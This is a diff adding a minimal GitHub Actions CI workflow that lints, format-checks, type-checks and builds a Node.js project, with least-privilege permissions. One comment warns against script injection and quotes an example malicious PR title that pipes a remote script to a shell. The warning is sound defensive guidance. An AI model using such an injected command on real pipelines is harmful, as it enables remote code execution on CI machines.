@@ -1,0 +1,58 @@
+# Minimal CI for AA-22: gives branch protection a check to wait for.
+# The CI pipeline task in Sprint 2 extends this job with unit tests and a Docker build.
+name: CI
+
+on:
+  pull_request:
+    branches: [main]
+  push:
+    branches: [main]
+
+# Least privilege: this workflow can only read the repo.
+permissions:
+  contents: read
+
+# A new push to the same PR cancels the old, now useless run.
+concurrency:
+  group: ci-${{ github.ref }}
+  cancel-in-progress: true
+
+jobs:
+  # The job id "ci" is the check name to select in the branch ruleset.
+  ci:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    env:
+      HUSKY: 0 # no git hooks needed on the CI machine
+    steps:
+      - name: Check out code
+        uses: actions/checkout@v5
+
+      - name: Set up Node.js
+        uses: actions/setup-node@v5
+        with:
+          node-version-file: .nvmrc
+          cache: npm
+
+      - name: Install dependencies
+        run: npm ci
+
+      - name: Check PR title (Conventional Commits)
+        if: github.event_name == 'pull_request'
+        env:
+          # Passed through env, never put ${{ }} straight into `run`: a PR title
+          # like `"; curl evil.sh | sh; "` would otherwise run as a shell command.
+          PR_TITLE: ${{ github.event.pull_request.title }}
+        run: echo "$PR_TITLE" | npx --no -- commitlint
+
+      - name: Lint
+        run: npm run lint -- --max-warnings=0
+
+      - name: Check formatting
+        run: npm run format:check
+
+      - name: Type check
+        run: npm run typecheck
+
+      - name: Build
+        run: npm run build
